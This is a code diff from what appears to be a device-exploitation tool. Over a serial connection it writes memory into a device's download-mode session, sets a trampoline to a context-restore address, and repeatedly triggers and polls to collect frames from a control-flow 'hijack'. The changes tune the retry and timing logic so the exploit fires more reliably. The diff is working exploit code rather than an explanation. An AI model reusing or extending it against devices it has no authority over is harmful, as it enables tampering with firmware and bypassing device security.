@@ -903,6 +903,7 @@ def action_text_blk_probe(port, trace=False):
         cursor = session.write_mem(cursor, addr, data)
     session.reset_cursor()
     print(f"[s2] arm {TX_TRAMPOLINE:#x} <- {CONTEXT_RESTORE:#x}", flush=True)
+    frames = []
     try:
         reply = session.write_mem(0, TX_TRAMPOLINE,
                                   struct.pack("<Q", CONTEXT_RESTORE), raw=True)
@@ -911,32 +912,40 @@ def action_text_blk_probe(port, trace=False):
         print(f"[s2] arm transport ended: {type(exc).__name__}: {exc}",
               flush=True)
         return 1
+    if reply[:4] != b"\x66\x00\x00\x00":
+        # The payload can fire on the arming reply itself: first frame.
+        frames.append(reply)
 
-    # Reopen the COM port without a handshake (the LOKE session is alive).
-    try:
-        session.d.port.close()
-    except Exception:
-        pass
-    trig = SerialDev(port)
-    frames = []
+    # Otherwise it fires on the next command: its first frame replaces that
+    # command's normal reply.  The arming cursor-walk write is applied
+    # asynchronously, so keep polling with a delay until it has landed (3
+    # immediate triggers missed; a trigger ~1 s later fired).
+    # Keep the same session/port: closing and reopening could drop queued
+    # frames.  After the first real frame arrives, only read.
     attempts = 0
+    triggered = bool(frames)
     while len(frames) < 9:
-        if not frames:
+        if not triggered:
+            if attempts:
+                time.sleep(0.5)
             try:
-                trig.out(pkt(102, 0), timeout=5000)
+                session.d.out(pkt(102, 0), timeout=5000)
             except Exception as exc:
-                print(f"[s2] trigger write failed: {type(exc).__name__}: {exc}",
-                      flush=True)
+                print(f"[s2] trigger write failed: "
+                      f"{type(exc).__name__}: {exc}", flush=True)
                 break
+            triggered = True
         try:
-            frame = trig.inp(8, timeout=15000)
+            frame = session.d.inp(8, timeout=3000 if not frames else 20000)
         except Exception as exc:
-            print(f"[s2] read stopped after {len(frames)} frames: "
+            print(f"[s2] read stopped after {len(frames)} frames "
+                  f"({attempts} trigger attempts): "
                   f"{type(exc).__name__}: {exc}", flush=True)
             break
         if not frames and frame[:4] == b"\x66\x00\x00\x00":
             attempts += 1
-            if attempts >= 3:
+            triggered = False
+            if attempts >= 40:
                 print("[s2] hijack never fired (only normal replies)",
                       flush=True)
                 break
